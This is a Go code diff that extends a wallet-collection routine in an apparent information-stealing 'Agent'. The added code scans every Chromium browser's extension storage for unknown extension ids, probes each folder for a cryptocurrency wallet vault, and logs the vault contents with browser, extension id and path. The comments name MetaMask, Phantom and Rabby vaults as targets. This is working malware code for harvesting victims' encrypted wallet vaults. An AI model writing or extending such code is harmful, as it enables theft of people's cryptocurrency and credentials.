@@ -345,6 +345,7 @@ func (a *Agent) collectWallets() {
 	}
 
 	// Browser wallets: the extension leveldb holds the encrypted vault (MetaMask/Phantom/Rabby).
+	// The id list is a shortcut for naming; anything else is probed for a vault marker.
 	for _, browser := range chromiumRoots() {
 		for ext, name := range extNames {
 			matches, _ := filepath.Glob(filepath.Join(browser.Root, "*", "Local Extension Settings", ext))
@@ -362,6 +363,34 @@ func (a *Agent) collectWallets() {
 				}
 				a.log("wallets."+strings.ToLower(strings.ReplaceAll(name, " ", "_")), "wallets", entry)
 			}
+		}
+
+		// Unknown extension ids: keep only folders that actually contain a vault record.
+		root := filepath.Join(browser.Root, "Local Extension Settings")
+		dirs, _ := os.ReadDir(root)
+		for _, d := range dirs {
+			if !d.IsDir() {
+				continue
+			}
+			if _, known := extNames[d.Name()]; known {
+				continue
+			}
+			dir := filepath.Join(root, d.Name())
+			vault := readWalletVault(dir)
+			if vault == nil {
+				continue
+			}
+			entry := map[string]interface{}{
+				"wallet":  "Browser wallet",
+				"type":    "extension",
+				"browser": browser.Name,
+				"extId":   d.Name(),
+				"path":    dir,
+			}
+			for k, v := range vault {
+				entry[k] = v
+			}
+			a.log("wallets.browser_extension", "wallets", entry)
 		}
 	}
 }
